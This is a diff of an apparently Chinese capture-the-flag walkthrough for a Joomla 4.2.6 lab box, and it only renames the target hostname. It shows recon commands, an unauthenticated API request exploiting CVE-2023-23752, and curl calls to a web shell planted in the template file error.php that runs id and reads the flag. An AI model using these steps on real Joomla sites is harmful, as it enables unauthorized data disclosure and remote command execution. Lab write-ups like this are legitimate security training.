@@ -13,14 +13,14 @@
 ```bash
 nmap -sC -sV -p80 <TARGET>
 ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
-  -u http://devvortex.htb/ -H 'Host: FUZZ.devvortex.htb'
+  -u http://devvortex.trytopwn.test/ -H 'Host: FUZZ.devvortex.trytopwn.test'
 ```
 
 确认主站与开发站点使用不同 Host header，但共享同一个 HTTP 服务：
 
 ```bash
-curl -i -H 'Host: devvortex.htb' http://<TARGET>/
-curl -i -H 'Host: dev.devvortex.htb' http://<TARGET>/administrator/
+curl -i -H 'Host: devvortex.trytopwn.test' http://<TARGET>/
+curl -i -H 'Host: dev.devvortex.trytopwn.test' http://<TARGET>/administrator/
 ```
 
 ## 2. 识别 Joomla 版本
@@ -28,7 +28,7 @@ curl -i -H 'Host: dev.devvortex.htb' http://<TARGET>/administrator/
 浏览器访问 Joomla 管理入口，并检查公开的版本清单：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.htb' \
+curl -sS -H 'Host: dev.devvortex.trytopwn.test' \
   http://<TARGET>/administrator/manifests/files/joomla.xml
 ```
 
@@ -39,7 +39,7 @@ XML 显示 Joomla 4.2.6。该版本落在 Joomla 官方公告所列 CVE-2023-237
 检查 Joomla Web Services API：
 
 ```bash
-curl -i -H 'Host: dev.devvortex.htb' \
+curl -i -H 'Host: dev.devvortex.trytopwn.test' \
   'http://<TARGET>/api/index.php/v1/config/application?public=true'
 ```
 
@@ -56,14 +56,14 @@ CVE-2023-23752 的访问控制缺陷使未认证请求能够读取本应受保�
 在 error.php 文件开头、Joomla 的 `defined('_JEXEC') or die;` 检查之前，插入一个仅用于本地靶场的命令输出处理段。保存后，通过 HTTP 请求该 PHP 文件，验证命令执行身份：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.htb' \
+curl -sS -H 'Host: dev.devvortex.trytopwn.test' \
   'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
 ```
 
 预期身份为 www-data。随后读取 Web Flag：
 
 ```bash
-curl -sS -H 'Host: dev.devvortex.htb' \
+curl -sS -H 'Host: dev.devvortex.trytopwn.test' \
   'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
 ```
 
